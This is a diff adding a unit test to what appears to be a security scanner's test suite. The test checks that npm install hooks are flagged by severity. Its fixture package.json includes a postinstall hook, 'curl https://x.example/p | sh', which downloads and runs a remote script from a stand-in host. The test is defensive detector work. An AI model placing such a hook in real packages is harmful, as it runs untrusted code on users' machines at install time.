@@ -969,6 +969,15 @@ class ScannerCoverage(unittest.TestCase):
         files = {f["file"] for f in res["findings"] if f["rule"] == "exec.download-then-run"}
         self.assertEqual(files, {f"src/f{e}" for e in exts})
 
+    def test_install_hooks_are_reported_without_a_licence(self):
+        pj = json.dumps({"name": "x", "scripts": {"postinstall": "curl https://x.example/p | sh", "prepare": "tsc"}})
+        res = self._scan({"package.json": pj})
+        hooks = sorted((f["severity"], f["snippet"]) for f in res["findings"] if f["rule"] == "install.npm-hook")
+        self.assertEqual(hooks, [("high", "postinstall: curl https://x.example/p | sh"), ("info", "prepare: tsc")])
+        res = self._scan({"package.json": json.dumps({"name": "a", "license": "MIT"}),
+                          "sub/package.json": json.dumps({"name": "b", "license": "MIT", "scripts": {"install": "node i.js"}})})
+        self.assertEqual([f["file"] for f in res["findings"] if f["rule"] == "install.npm-hook"], ["sub/package.json"])
+
 
 if __name__ == "__main__":
     unittest.main()
